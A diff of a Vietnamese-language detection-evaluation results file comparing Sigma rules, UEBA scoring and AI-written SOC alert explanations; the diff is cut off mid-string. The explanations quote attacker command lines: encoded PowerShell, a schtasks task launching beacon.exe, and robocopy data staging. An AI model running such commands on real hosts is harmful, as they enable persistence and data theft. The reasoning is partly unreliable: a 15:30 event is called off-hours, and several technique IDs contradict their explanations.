@@ -25,7 +25,7 @@
       "recall": 62.5,
       "f1": 0.6667,
       "fpr": 66.67,
-      "avg_detection_time_ms": 0.06
+      "avg_detection_time_ms": 0.104
     },
     "ueba": {
       "tp": 6,
@@ -36,7 +36,7 @@
       "recall": 75.0,
       "f1": 0.8571,
       "fpr": 0.0,
-      "avg_detection_time_ms": 0.607
+      "avg_detection_time_ms": 4.118
     },
     "combined_sigma_ueba": {
       "tp": 8,
@@ -47,7 +47,7 @@
       "recall": 100.0,
       "f1": 1.0,
       "fpr": 0.0,
-      "avg_detection_time_ms": 67.145
+      "avg_detection_time_ms": 54.243
     }
   },
   "self_evolving_dynamic_sigma": {
@@ -73,8 +73,8 @@
           "robocopy.exe"
         ],
         "hot_reload_verified": true,
-        "subsequent_match_time_ms": 0.304,
-        "yaml_file": "rules\\dynamic_sigma_generated.yml"
+        "subsequent_match_time_ms": 0.12,
+        "yaml_file": "C:\\DACN\\rules\\dynamic_sigma_generated.yml"
       },
       {
         "rule_id": "sigma-dyn-auto-case-08-attack-greyzone-in-hours-certutil-lolbin",
@@ -94,8 +94,8 @@
           "-split"
         ],
         "hot_reload_verified": true,
-        "subsequent_match_time_ms": 0.171,
-        "yaml_file": "rules\\dynamic_sigma_generated.yml"
+        "subsequent_match_time_ms": 0.09,
+        "yaml_file": "C:\\DACN\\rules\\dynamic_sigma_generated.yml"
       },
       {
         "rule_id": "sigma-dyn-auto-case-09-attack-killchain-discovery-to-registry-run",
@@ -116,8 +116,8 @@
           "c:\\users\\public"
         ],
         "hot_reload_verified": true,
-        "subsequent_match_time_ms": 0.352,
-        "yaml_file": "rules\\dynamic_sigma_generated.yml"
+        "subsequent_match_time_ms": 0.11,
+        "yaml_file": "C:\\DACN\\rules\\dynamic_sigma_generated.yml"
       }
     ]
   },
@@ -133,8 +133,8 @@
           "multi_model_consensus_judge"
         ],
         "auto_generated_sigma_rule": "sigma-dyn-auto-case-07-attack-lotl-offhours-staging",
-        "reason_ueba_caught": "Hoạt động trái khung giờ lịch sử (02:15 ngoài giờ chuẩn 08:00–17:00 của user user_vanphong); Gom và nén dữ liệu vào thư mục tạm (Data Staging / Collection); Độ ngẫu nhiên dòng lệnh cao bất thường (Shannon Entropy H=4.65 bits/char ≥ 4.35); Gom và nén dữ liệu vào thư mục tạm (Data Staging / Collection); Độ ngẫu nhiên dòng lệnh cao bất thường (Shannon Entropy H=4.37 bits/char ≥ 4.35); Tiến trình mới chưa từng có trong lịch sử user văn phòng: robocopy.exe, tar.exe; Chuỗi tiến trình bất thường: wmiprvse.exe -> tar.exe, wmiprvse.exe -> robocopy.exe",
-        "reason_sigma_missed": "Kẻ tấn công chỉ sử dụng công cụ hợp sẵn của Windows (robocopy, tar, certutil, reg) mà không khớp bộ chữ ký tĩnh đang bật của Sigma. Sau khi bắt được, cơ chế kết hợp đã sinh luật Sigma Động 'sigma-dyn-auto-case-07-attack-lotl-offhours-staging' vào rules\\dynamic_sigma_generated.yml để bắt tức thì ở lần sau."
+        "reason_ueba_caught": "Hoạt động trái khung giờ lịch sử (02:15 ngoài giờ chuẩn 08:00–17:00 của user user_vanphong); Gom và nén dữ liệu vào thư mục tạm (Data Staging / Collection); Gom và nén dữ liệu vào thư mục tạm (Data Staging / Collection); Độ ngẫu nhiên dòng lệnh cao bất thường (Shannon Entropy H=4.65 bits/char ≥ 4.35); Tiến trình mới chưa từng có trong lịch sử user văn phòng: robocopy.exe, tar.exe; Chuỗi tiến trình bất thường: wmiprvse.exe -> robocopy.exe, wmiprvse.exe -> tar.exe",
+        "reason_sigma_missed": "Kẻ tấn công chỉ sử dụng công cụ hợp sẵn của Windows (robocopy, tar, certutil, reg) mà không khớp bộ chữ ký tĩnh đang bật của Sigma. Sau khi bắt được, cơ chế kết hợp đã sinh luật Sigma Động 'sigma-dyn-auto-case-07-attack-lotl-offhours-staging' vào C:\\DACN\\rules\\dynamic_sigma_generated.yml để bắt tức thì ở lần sau."
       },
       {
         "case_id": "case-08-attack-greyzone-in-hours-certutil-lolbin",
@@ -147,7 +147,7 @@
         ],
         "auto_generated_sigma_rule": "sigma-dyn-auto-case-08-attack-greyzone-in-hours-certutil-lolbin",
         "reason_ueba_caught": "Hoạt động trái khung giờ lịch sử (15:30 ngoài giờ chuẩn 08:00–17:00 của user user_vanphong); Tải tệp từ bên ngoài qua công cụ hệ thống LOLBin (certutil / urlcache); Độ ngẫu nhiên dòng lệnh cao bất thường (Shannon Entropy H=4.63 bits/char ≥ 4.35); Tiến trình mới chưa từng có trong lịch sử user văn phòng: certutil.exe; Chuỗi tiến trình bất thường: cmd.exe -> certutil.exe",
-        "reason_sigma_missed": "Kẻ tấn công chỉ sử dụng công cụ hợp sẵn của Windows (robocopy, tar, certutil, reg) mà không khớp bộ chữ ký tĩnh đang bật của Sigma. Sau khi bắt được, cơ chế kết hợp đã sinh luật Sigma Động 'sigma-dyn-auto-case-08-attack-greyzone-in-hours-certutil-lolbin' vào rules\\dynamic_sigma_generated.yml để bắt tức thì ở lần sau."
+        "reason_sigma_missed": "Kẻ tấn công chỉ sử dụng công cụ hợp sẵn của Windows (robocopy, tar, certutil, reg) mà không khớp bộ chữ ký tĩnh đang bật của Sigma. Sau khi bắt được, cơ chế kết hợp đã sinh luật Sigma Động 'sigma-dyn-auto-case-08-attack-greyzone-in-hours-certutil-lolbin' vào C:\\DACN\\rules\\dynamic_sigma_generated.yml để bắt tức thì ở lần sau."
       },
       {
         "case_id": "case-09-attack-killchain-discovery-to-registry-run",
@@ -160,7 +160,7 @@
         ],
         "auto_generated_sigma_rule": "sigma-dyn-auto-case-09-attack-killchain-discovery-to-registry-run",
         "reason_ueba_caught": "Hoạt động trái khung giờ lịch sử (01:40 ngoài giờ chuẩn 08:00–17:00 của user user_vanphong); Cài đặt khóa khởi động cùng Windows (Registry Run Key Persistence); Độ ngẫu nhiên dòng lệnh cao bất thường (Shannon Entropy H=4.92 bits/char ≥ 4.35); Tiến trình mới chưa từng có trong lịch sử user văn phòng: reg.exe; Chuỗi tiến trình bất thường: cmd.exe -> reg.exe",
-        "reason_sigma_missed": "Kẻ tấn công chỉ sử dụng công cụ hợp sẵn của Windows (robocopy, tar, certutil, reg) mà không khớp bộ chữ ký tĩnh đang bật của Sigma. Sau khi bắt được, cơ chế kết hợp đã sinh luật Sigma Động 'sigma-dyn-auto-case-09-attack-killchain-discovery-to-registry-run' vào rules\\dynamic_sigma_generated.yml để bắt tức thì ở lần sau."
+        "reason_sigma_missed": "Kẻ tấn công chỉ sử dụng công cụ hợp sẵn của Windows (robocopy, tar, certutil, reg) mà không khớp bộ chữ ký tĩnh đang bật của Sigma. Sau khi bắt được, cơ chế kết hợp đã sinh luật Sigma Động 'sigma-dyn-auto-case-09-attack-killchain-discovery-to-registry-run' vào C:\\DACN\\rules\\dynamic_sigma_generated.yml để bắt tức thì ở lần sau."
       }
     ],
     "sigma_caught_ueba_missed": [
@@ -171,7 +171,7 @@
         "sigma_rules": [
           "sigma-win-security-log-cleared"
         ],
-        "ueba_score": 25,
+        "ueba_score": 50,
         "react_patterns": [
           "sigma_vs_ueba_arbitration_promote_critical_sigma",
           "multi_model_consensus_judge"
@@ -186,7 +186,7 @@
         "sigma_rules": [
           "sigma-win-lsass-credential-dump-rundll32"
         ],
-        "ueba_score": 20,
+        "ueba_score": 40,
         "react_patterns": [
           "sigma_vs_ueba_arbitration_promote_critical_sigma",
           "multi_model_consensus_judge"
@@ -233,15 +233,15 @@
       "expected": "BENIGN",
       "sigma_result": "PASS",
       "sigma_status": "TN",
-      "sigma_time_ms": 0.05,
+      "sigma_time_ms": 0.313,
       "ueba_score": 0,
       "ueba_result": "NORMAL",
       "ueba_status": "TN",
-      "ueba_time_ms": 0.115,
+      "ueba_time_ms": 0.465,
       "combined_score": 0,
       "combined_result": "NORMAL",
       "combined_status": "TN",
-      "combined_time_ms": 14.41,
+      "combined_time_ms": 48.225,
       "react_verdict_type": "CONFIRMED_BENIGN",
       "react_patterns": [
         "multi_model_consensus_judge"
@@ -257,15 +257,15 @@
       "expected": "BENIGN",
       "sigma_result": "ALERT",
       "sigma_status": "FP",
-      "sigma_time_ms": 0.05,
+      "sigma_time_ms": 0.383,
       "ueba_score": 25,
       "ueba_result": "NORMAL",
       "ueba_status": "TN",
-      "ueba_time_ms": 0.096,
+      "ueba_time_ms": 0.279,
       "combined_score": 20,
       "combined_result": "NORMAL",
       "combined_status": "TN",
-      "combined_time_ms": 62.588,
+      "combined_time_ms": 48.083,
       "react_verdict_type": "CONFIRMED_BENIGN",
       "react_patterns": [
         "multi_model_consensus_judge"
@@ -281,15 +281,15 @@
       "expected": "BENIGN",
       "sigma_result": "ALERT",
       "sigma_status": "FP",
-      "sigma_time_ms": 0.159,
+      "sigma_time_ms": 0.05,
       "ueba_score": 0,
       "ueba_result": "NORMAL",
       "ueba_status": "TN",
-      "ueba_time_ms": 0.245,
+      "ueba_time_ms": 0.151,
       "combined_score": 0,
       "combined_result": "NORMAL",
       "combined_status": "TN",
-      "combined_time_ms": 62.388,
+      "combined_time_ms": 29.666,
       "react_verdict_type": "FALSE_POSITIVE_SUPPRESSED",
       "react_patterns": [
         "sigma_vs_ueba_arbitration_suppress_fp",
@@ -310,11 +310,11 @@
       "ueba_score": 100,
       "ueba_result": "ANOMALY",
       "ueba_status": "TP",
-      "ueba_time_ms": 0.118,
+      "ueba_time_ms": 16.222,
       "combined_score": 100,
       "combined_result": "DETECTED",
       "combined_status": "TP",
-      "combined_time_ms": 70.609,
+      "combined_time_ms": 40.872,
       "react_verdict_type": "CONFIRMED_ANOMALY",
       "react_patterns": [
         "skill:process_lineage_forensics",
@@ -335,11 +335,11 @@
       "ueba_score": 100,
       "ueba_result": "ANOMALY",
       "ueba_status": "TP",
-      "ueba_time_ms": 1.92,
+      "ueba_time_ms": 1.029,
       "combined_score": 100,
       "combined_result": "DETECTED",
       "combined_status": "TP",
-      "combined_time_ms": 61.404,
+      "combined_time_ms": 47.387,
       "react_verdict_type": "KILL_CHAIN_DETECTED",
       "react_patterns": [
         "multi_stage_kill_chain",
@@ -356,15 +356,15 @@
       "expected": "MALICIOUS",
       "sigma_result": "ALERT",
       "sigma_status": "TP",
-      "sigma_time_ms": 0.051,
+      "sigma_time_ms": 0.05,
       "ueba_score": 100,
       "ueba_result": "ANOMALY",
       "ueba_status": "TP",
-      "ueba_time_ms": 1.192,
+      "ueba_time_ms": 25.659,
       "combined_score": 100,
       "combined_result": "DETECTED",
       "combined_status": "TP",
-      "combined_time_ms": 72.526,
+      "combined_time_ms": 97.556,
       "react_verdict_type": "KILL_CHAIN_DETECTED",
       "react_patterns": [
         "cross_channel_correlation",
@@ -386,11 +386,11 @@
       "ueba_score": 100,
       "ueba_result": "ANOMALY",
       "ueba_status": "TP",
-      "ueba_time_ms": 0.189,
+      "ueba_time_ms": 0.913,
       "combined_score": 100,
       "combined_result": "DETECTED",
       "combined_status": "TP",
-      "combined_time_ms": 119.377,
+      "combined_time_ms": 138.942,
       "react_verdict_type": "CONFIRMED_ANOMALY",
       "react_patterns": [
         "skill:process_lineage_forensics",
@@ -411,11 +411,11 @@
       "ueba_score": 100,
       "ueba_result": "ANOMALY",
       "ueba_status": "TP",
-      "ueba_time_ms": 0.122,
+      "ueba_time_ms": 0.294,
       "combined_score": 100,
       "combined_result": "DETECTED",
       "combined_status": "TP",
-      "combined_time_ms": 69.289,
+      "combined_time_ms": 39.118,
       "react_verdict_type": "KILL_CHAIN_DETECTED",
       "react_patterns": [
         "multi_stage_kill_chain",
@@ -436,11 +436,11 @@
       "ueba_score": 100,
       "ueba_result": "ANOMALY",
       "ueba_status": "TP",
-      "ueba_time_ms": 2.349,
+      "ueba_time_ms": 0.113,
       "combined_score": 100,
       "combined_result": "DETECTED",
       "combined_status": "TP",
-      "combined_time_ms": 92.089,
+      "combined_time_ms": 40.983,
       "react_verdict_type": "KILL_CHAIN_DETECTED",
       "react_patterns": [
         "multi_stage_kill_chain",
@@ -458,14 +458,14 @@
       "sigma_result": "ALERT",
       "sigma_status": "TP",
       "sigma_time_ms": 0.05,
-      "ueba_score": 25,
+      "ueba_score": 50,
       "ueba_result": "NORMAL",
       "ueba_status": "FN",
-      "ueba_time_ms": 0.239,
+      "ueba_time_ms": 0.08,
       "combined_score": 90,
       "combined_result": "DETECTED",
       "combined_status": "TP",
-      "combined_time_ms": 47.433,
+      "combined_time_ms": 20.769,
       "react_verdict_type": "SIGMA_CRITICAL_CONFIRMED",
       "react_patterns": [
         "sigma_vs_ueba_arbitration_promote_critical_sigma",
@@ -483,14 +483,14 @@
       "sigma_result": "ALERT",
       "sigma_status": "TP",
       "sigma_time_ms": 0.05,
-      "ueba_score": 20,
+      "ueba_score": 40,
       "ueba_result": "NORMAL",
       "ueba_status": "FN",
-      "ueba_time_ms": 0.097,
+      "ueba_time_ms": 0.093,
       "combined_score": 90,
       "combined_result": "DETECTED",
       "combined_status": "TP",
-      "combined_time_ms": 66.484,
+      "combined_time_ms": 45.075,
       "react_verdict_type": "SIGMA_CRITICAL_CONFIRMED",
       "react_patterns": [
         "sigma_vs_ueba_arbitration_promote_critical_sigma",
@@ -498,189 +498,51 @@
       ],
       "dynamic_sigma_evolved_rule": "",
       "sigma_details": "sigma-win-lsass-credential-dump-rundll32",
-      "ueba_details": "Độ ngẫu nhiên dòng lệnh cao bất thường (Shannon Entropy H=4.75 bits/char ≥ 4.35)"
+      "ueba_details": "Dấu hiệu truy cập bộ nhớ tiến trình nhạy cảm (cần đối chiếu chữ ký Critical)"
     }
   ],
-  "real_f1": 0.4,
-  "real_handoff_evaluation": {
-    "source_file": "data\\atomic\\cases.jsonl",
-    "cases": 4,
-    "malicious_cases": 1,
-    "benign_cases": 3,
-    "total_events": 117,
-    "real_f1": 0.4,
-    "methods": {
-      "sigma": {
-        "tp": 1,
-        "fp": 3,
-        "fn": 0,
-        "tn": 0,
-        "precision": 25.0,
-        "recall": 100.0,
-        "f1": 0.4,
-        "fpr": 100.0,
-        "avg_detection_time_ms": 0.252
-      },
-      "ueba": {
-        "tp": 1,
-        "fp": 2,
-        "fn": 0,
-        "tn": 1,
-        "precision": 33.33,
-        "recall": 100.0,
-        "f1": 0.5,
-        "fpr": 66.67,
-        "avg_detection_time_ms": 1.548
-      },
-      "combined_sigma_ueba": {
-        "tp": 1,
-        "fp": 3,
-        "fn": 0,
-        "tn": 0,
-        "precision": 25.0,
-        "recall": 100.0,
-        "f1": 0.4,
-        "fpr": 100.0,
-        "avg_detection_time_ms": 77.432
-      }
+  "ai_explanations": [
+    {
+      "case_id": "case-04-attack-encoded-powershell",
+      "technique_id": "T1059.001",
+      "explanation_markdown": "### 🛡️ CẢNH BÁO BẤT THƯỜNG UEBA: [CRITICAL] Điểm Lệch Chuẩn 100/100\n- **Đối tượng (User, Host)**: `user_vanphong` trên máy `DESKTOP-3K305I1`\n- **Kỹ thuật MITRE ATT&CK**: `T1059.001` — Command and Scripting: PowerShell (Lệnh PowerShell mã hóa Base64)\n- **Chiến thuật**: Thực thi lệnh mã độc (Execution)\n\n#### 1. Lời Giải Thích Ngữ Cảnh Từ AI Agent:\n> Tài khoản `user_vanphong` trên máy trạm `DESKTOP-3K305I1` trong 5 ngày lịch sử hoàn toàn là nhân sự văn phòng bình thường, chỉ mở tài liệu Office và duyệt web trong giờ hành chính (08:00–17:00), chưa từng có tiền lệ sử dụng công cụ dòng lệnh hệ thống. Tuy nhiên, vào thời điểm 23:10:00 ngày 10/11/2026, tài khoản này bất ngờ thực thi hoạt động trái khung giờ lịch sử (23:10 ngoài giờ chuẩn 08:00–17:00 của user user_vanphong) (chuỗi lệnh: `powershell.exe -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA`...). Hành vi này trùng khớp với chiến thuật **Thực thi lệnh mã độc (Execution)** (kỹ thuật **T1059.001**), cho thấy dấu hiệu tài khoản đã bị kẻ tấn công chiếm quyền điều khiển (Account Takeover) hoặc mã độc cắm chốt nằm vùng thực thi ngầm.\n\n#### 2. Đối Chiếu Hồ Sơ Lịch Sử & Hành Vi Quan Sát:\n- **Thói quen lịch sử**: Tài khoản `user_vanphong` có vai trò nhân viên văn phòng. Trong 5 ngày qua chỉ hoạt động trong khung giờ 08:00–17:00 các ngày làm việc, chủ yếu sử dụng các ứng dụng `winword.exe, excel.exe, chrome.exe, explorer.exe`. Tỷ lệ dùng công cụ dòng lệnh quản trị chỉ chiếm 0.0% tổng số sự kiện.\n- **Hành vi vừa diễn ra**: Vào lúc 23:10:00 ngày 10/11/2026, hệ thống ghi nhận 1 sự kiện Windows liên tiếp. Lý do cảnh báo: Hoạt động trái khung giờ lịch sử (23:10 ngoài giờ chuẩn 08:00–17:00 của user user_vanphong); Phát hiện lệnh PowerShell làm rối/mã hóa Base64 (-EncodedCommand / IEX); Độ ngẫu nhiên dòng lệnh cao bất thường (Shannon Entropy H=4.67 bits/char ≥ 4.35); Tiến trình mới chưa từng có trong lịch sử user văn phòng: powershell.exe; Chuỗi tiến trình bất thường: winword.exe -> powershell.exe.\n\n#### 3. Khuyến Nghị Hành Động (SOC Recommendations):\n- [ ] Khóa tạm thời phiên đăng nhập của tài khoản `user_vanphong` và yêu cầu xác thực lại đa yếu tố (MFA).\n- [ ] Cô lập máy trạm `DESKTOP-3K305I1` khỏi dải mạng nội bộ nếu phát hiện tiến trình lạ vẫn đang duy trì kết nối.\n- [ ] Kiểm tra lại toàn bộ Scheduled Tasks và dịch vụ khởi động tự động vừa được đăng ký gần nhất.\n- [ ] Trích xuất bộ EVTX trong khung giờ 23:10:00 ngày 10/11/2026 để đối chiếu pháp chứng số chuyên sâu."
     },
-    "sequence_correlator": {
-      "cases": 4,
-      "metrics": {
-        "true_positive": 1,
-        "false_positive": 3,
-        "false_negative": 0,
-        "true_negative": 0,
-        "precision": 0.25,
-        "recall": 1.0,
-        "f1": 0.4,
-        "false_positive_rate": 1.0,
-        "avg_detection_time_ms": 0.0
-      },
-      "predictions": [
-        {
-          "case_id": "baseline-day-01",
-          "expected_detected": false,
-          "predicted_detected": true,
-          "max_score": 80
-        },
-        {
-          "case_id": "atomic-T1059-001-test-01",
-          "expected_detected": true,
-          "predicted_detected": true,
-          "max_score": 100
-        },
-        {
-          "case_id": "baseline-day-02",
-          "expected_detected": false,
-          "predicted_detected": true,
-          "max_score": 80
-        },
-        {
-          "case_id": "baseline-day-03",
-          "expected_detected": false,
-          "predicted_detected": true,
-          "max_score": 100
-        }
-      ]
+    {
+      "case_id": "case-05-attack-schtasks-persistence",
+      "technique_id": "T1053.005",
+      "explanation_markdown": "### 🛡️ CẢNH BÁO BẤT THƯỜNG UEBA: [CRITICAL] Điểm Lệch Chuẩn 100/100\n- **Đối tượng (User, Host)**: `user_vanphong` trên máy `DESKTOP-3K305I1`\n- **Kỹ thuật MITRE ATT&CK**: `T1053.005` — Scheduled Task/Job (Tạo tác vụ chạy ngầm định kỳ)\n- **Chiến thuật**: Duy trì truy cập / Cắm chốt (Persistence)\n\n#### 1. Lời Giải Thích Ngữ Cảnh Từ AI Agent:\n> Tài khoản `user_vanphong` trên máy trạm `DESKTOP-3K305I1` trong 5 ngày lịch sử hoàn toàn là nhân sự văn phòng bình thường, chỉ mở tài liệu Office và duyệt web trong giờ hành chính (08:00–17:00), chưa từng có tiền lệ sử dụng công cụ dòng lệnh hệ thống. Tuy nhiên, vào thời điểm 22:45:00 ngày 10/11/2026, tài khoản này bất ngờ thực thi hoạt động trái khung giờ lịch sử (22:45 ngoài giờ chuẩn 08:00–17:00 của user user_vanphong) (chuỗi lệnh: `schtasks.exe /create /tnSystemUpdater /tr C:\\Users\\Public\\beacon.exe /sc minute `...). Hành vi này trùng khớp với chiến thuật **Duy trì truy cập / Cắm chốt (Persistence)** (kỹ thuật **T1053.005**), cho thấy dấu hiệu tài khoản đã bị kẻ tấn công chiếm quyền điều khiển (Account Takeover) hoặc mã độc cắm chốt nằm vùng thực thi ngầm.\n\n#### 2. Đối Chiếu Hồ Sơ Lịch Sử & Hành Vi Quan Sát:\n- **Thói quen lịch sử**: Tài khoản `user_vanphong` có vai trò nhân viên văn phòng. Trong 5 ngày qua chỉ hoạt động trong khung giờ 08:00–17:00 các ngày làm việc, chủ yếu sử dụng các ứng dụng `winword.exe, excel.exe, chrome.exe, explorer.exe`. Tỷ lệ dùng công cụ dòng lệnh quản trị chỉ chiếm 0.0% tổng số sự kiện.\n- **Hành vi vừa diễn ra**: Vào lúc 22:45:00 ngày 10/11/2026, hệ thống ghi nhận 1 sự kiện Windows liên tiếp. Lý do cảnh báo: Hoạt động trái khung giờ lịch sử (22:45 ngoài giờ chuẩn 08:00–17:00 của user user_vanphong); Tạo tác vụ chạy ngầm Scheduled Task (schtasks /create); Độ ngẫu nhiên dòng lệnh cao bất thường (Shannon Entropy H=4.46 bits/char ≥ 4.35); Tiến trình mới chưa từng có trong lịch sử user văn phòng: schtasks.exe; Chuỗi tiến trình bất thường: cmd.exe -> schtasks.exe.\n\n#### 3. Khuyến Nghị Hành Động (SOC Recommendations):\n- [ ] Khóa tạm thời phiên đăng nhập của tài khoản `user_vanphong` và yêu cầu xác thực lại đa yếu tố (MFA).\n- [ ] Cô lập máy trạm `DESKTOP-3K305I1` khỏi dải mạng nội bộ nếu phát hiện tiến trình lạ vẫn đang duy trì kết nối.\n- [ ] Kiểm tra lại toàn bộ Scheduled Tasks và dịch vụ khởi động tự động vừa được đăng ký gần nhất.\n- [ ] Trích xuất bộ EVTX trong khung giờ 22:45:00 ngày 10/11/2026 để đối chiếu pháp chứng số chuyên sâu."
     },
-    "case_by_case": [
-      {
-        "case_id": "baseline-day-01",
-        "technique_id": "BASELINE",
-        "name": "Routine",
-        "expected": "BENIGN",
-        "sigma_result": "ALERT",
-        "sigma_status": "FP",
-        "sigma_time_ms": 0.267,
-        "ueba_score": 65,
-        "ueba_result": "ANOMALY",
-        "ueba_status": "FP",
-        "ueba_time_ms": 0.963,
-        "combined_score": 65,
-        "combined_result": "DETECTED",
-        "combined_status": "FP",
-        "combined_time_ms": 45.956,
-        "react_verdict_type": "CONFIRMED_ANOMALY",
-        "react_patterns": [
-          "multi_model_consensus_judge"
-        ],
-        "dynamic_sigma_evolved_rule": "",
-        "sigma_details": "sigma-win-powershell-process-enumeration",
-        "ueba_details": "Độ ngẫu nhiên dòng lệnh cao bất thường (Shannon Entropy H=4.44 bits/char ≥ 4.35)"
-      },
-      {
-        "case_id": "atomic-T1059-001-test-01",
-        "technique_id": "T1059.001",
-        "name": "Atomic T1059.001 Test 1 - PowerShell EncodedCommand Execution",
-        "expected": "MALICIOUS",
-        "sigma_result": "ALERT",
-        "sigma_status": "TP",
-        "sigma_time_ms": 0.383,
-        "ueba_score": 100,
-        "ueba_result": "ANOMALY",
-        "ueba_status": "TP",
-        "ueba_time_ms": 4.101,
-        "combined_score": 100,
-        "combined_result": "DETECTED",
-        "combined_status": "TP",
-        "combined_time_ms": 134.713,
-        "react_verdict_type": "CONFIRMED_ANOMALY",
-        "react_patterns": [
-          "multi_model_consensus_judge"
-        ],
-        "dynamic_sigma_evolved_rule": "",
-        "sigma_details": "sigma-win-powershell-process-enumeration, sigma-win-powershell-encoded-cmd",
-        "ueba_details": "Độ ngẫu nhiên dòng lệnh cao bất thường (Shannon Entropy H=5.17 bits/char ≥ 4.35)"
-      },
-      {
-        "case_id": "baseline-day-02",
-        "technique_id": "BASELINE",
-        "name": "Routine",
-        "expected": "BENIGN",
-        "sigma_result": "ALERT",
-        "sigma_status": "FP",
-        "sigma_time_ms": 0.052,
-        "ueba_score": 20,
-        "ueba_result": "NORMAL",
-        "ueba_status": "TN",
-        "ueba_time_ms": 0.163,
-        "combined_score": 65,
-        "combined_result": "DETECTED",
-        "combined_status": "FP",
-        "combined_time_ms": 24.533,
-        "react_verdict_type": "CONFIRMED_BENIGN",
-        "react_patterns": [
-          "multi_model_consensus_judge"
-        ],
-        "dynamic_sigma_evolved_rule": "",
-        "sigma_details": "sigma-win-powershell-process-enumeration",
-        "ueba_details": "Độ ngẫu nhiên dòng lệnh cao bất thường (Shannon Entropy H=5.17 bits/char ≥ 4.35)"
-      },
-      {
-        "case_id": "baseline-day-03",
-        "technique_id": "BASELINE",
-        "name": "Routine",
-        "expected": "BENIGN",
-        "sigma_result": "ALERT",
-        "sigma_status": "FP",
-        "sigma_time_ms": 0.304,
-        "ueba_score": 100,
-        "ueba_result": "ANOMALY",
-        "ueba_status": "FP",
-        "ueba_time_ms": 0.966,
-        "combined_score": 100,
-        "combined_result": "DETECTED",
-        "combined_status": "FP",
-        "combined_time_ms": 104.527,
-        "react_verdict_type": "CONFIRMED_ANOMALY",
-        "react_patterns": [
-          "multi_model_consensus_judge"
-        ],
-        "dynamic_sigma_evolved_rule": "",
-        "sigma_details": "sigma-win-powershell-process-enumeration",
-        "ueba_details": "Độ ngẫu nhiên dòng lệnh cao bất thường (Shannon Entropy H=5.17 bits/char ≥ 4.35)"
-      }
-    ]
-  }
+    {
+      "case_id": "case-06-attack-winrm-cross-channel-correlation",
+      "technique_id": "T1021.006",
+      "explanation_markdown": "### 🛡️ CẢNH BÁO BẤT THƯỜNG UEBA: [CRITICAL] Điểm Lệch Chuẩn 100/100\n- **Đối tượng (User, Host)**: `user_vanphong` trên máy `DESKTOP-3K305I1`\n- **Kỹ thuật MITRE ATT&CK**: `T1059.001` — Command and Scripting: PowerShell (Lệnh PowerShell mã hóa Base64)\n- **Chiến thuật**: Thực thi lệnh mã độc (Execution)\n\n#### 1. Lời Giải Thích Ngữ Cảnh Từ AI Agent:\n> Tài khoản `user_vanphong` trên máy trạm `DESKTOP-3K305I1` trong 5 ngày lịch sử hoàn toàn là nhân sự văn phòng bình thường, chỉ mở tài liệu Office và duyệt web trong giờ hành chính (08:00–17:00), chưa từng có tiền lệ sử dụng công cụ dòng lệnh hệ thống. Tuy nhiên, vào thời điểm 21:00:00 ngày 10/11/2026, tài khoản này bất ngờ thực thi hoạt động trái khung giờ lịch sử (21:00 ngoài giờ chuẩn 08:00–17:00 của user user_vanphong) (chuỗi lệnh: `powershell.exe -EncodedCommand SQBFAFgA`...). Hành vi này trùng khớp với chiến thuật **Thực thi lệnh mã độc (Execution)** (kỹ thuật **T1059.001**), cho thấy dấu hiệu tài khoản đã bị kẻ tấn công chiếm quyền điều khiển (Account Takeover) hoặc mã độc cắm chốt nằm vùng thực thi ngầm.\n\n#### 2. Đối Chiếu Hồ Sơ Lịch Sử & Hành Vi Quan Sát:\n- **Thói quen lịch sử**: Tài khoản `user_vanphong` có vai trò nhân viên văn phòng. Trong 5 ngày qua chỉ hoạt động trong khung giờ 08:00–17:00 các ngày làm việc, chủ yếu sử dụng các ứng dụng `winword.exe, excel.exe, chrome.exe, explorer.exe`. Tỷ lệ dùng công cụ dòng lệnh quản trị chỉ chiếm 0.0% tổng số sự kiện.\n- **Hành vi vừa diễn ra**: Vào lúc 21:00:00 ngày 10/11/2026, hệ thống ghi nhận 3 sự kiện Windows liên tiếp. Lý do cảnh báo: Hoạt động trái khung giờ lịch sử (21:00 ngoài giờ chuẩn 08:00–17:00 của user user_vanphong); Phát hiện lệnh PowerShell làm rối/mã hóa Base64 (-EncodedCommand / IEX); Phát hiện lệnh PowerShell làm rối/mã hóa Base64 (-EncodedCommand / IEX); Độ ngẫu nhiên dòng lệnh cao bất thường (Shannon Entropy H=5.12 bits/char ≥ 4.35); Tiến trình mới chưa từng có trong lịch sử user văn phòng: powershell.exe; Chuỗi tiến trình bất thường: winrs.exe -> powershell.exe.\n\n#### 3. Khuyến Nghị Hành Động (SOC Recommendations):\n- [ ] Khóa tạm thời phiên đăng nhập của tài khoản `user_vanphong` và yêu cầu xác thực lại đa yếu tố (MFA).\n- [ ] Cô lập máy trạm `DESKTOP-3K305I1` khỏi dải mạng nội bộ nếu phát hiện tiến trình lạ vẫn đang duy trì kết nối.\n- [ ] Kiểm tra lại toàn bộ Scheduled Tasks và dịch vụ khởi động tự động vừa được đăng ký gần nhất.\n- [ ] Trích xuất bộ EVTX trong khung giờ 21:00:00 ngày 10/11/2026 để đối chiếu pháp chứng số chuyên sâu."
+    },
+    {
+      "case_id": "case-07-attack-lotl-offhours-staging",
+      "technique_id": "T1078.003",
+      "explanation_markdown": "### 🛡️ CẢNH BÁO BẤT THƯỜNG UEBA: [CRITICAL] Điểm Lệch Chuẩn 100/100\n- **Đối tượng (User, Host)**: `user_vanphong` trên máy `DESKTOP-3K305I1`\n- **Kỹ thuật MITRE ATT&CK**: `T1560.001` — Archive Collected Data (Nén dữ liệu vào thư mục tạm)\n- **Chiến thuật**: Thu thập & Nén dữ liệu (Collection)\n\n#### 1. Lời Giải Thích Ngữ Cảnh Từ AI Agent:\n> Tài khoản `user_vanphong` trên máy trạm `DESKTOP-3K305I1` trong 5 ngày lịch sử hoàn toàn là nhân sự văn phòng bình thường, chỉ mở tài liệu Office và duyệt web trong giờ hành chính (08:00–17:00), chưa từng có tiền lệ sử dụng công cụ dòng lệnh hệ thống. Tuy nhiên, vào thời điểm 02:15:00 ngày 11/11/2026, tài khoản này bất ngờ thực thi hoạt động trái khung giờ lịch sử (02:15 ngoài giờ chuẩn 08:00–17:00 của user user_vanphong) (chuỗi lệnh: `robocopy.exe C:\\Users\\user_vanphong\\Documents C:\\Users\\Public\\Stage *.docx *.xls`...). Hành vi này trùng khớp với chiến thuật **Thu thập & Nén dữ liệu (Collection)** (kỹ thuật **T1560.001**), cho thấy dấu hiệu tài khoản đã bị kẻ tấn công chiếm quyền điều khiển (Account Takeover) hoặc mã độc cắm chốt nằm vùng thực thi ngầm.\n\n#### 2. Đối Chiếu Hồ Sơ Lịch Sử & Hành Vi Quan Sát:\n- **Thói quen 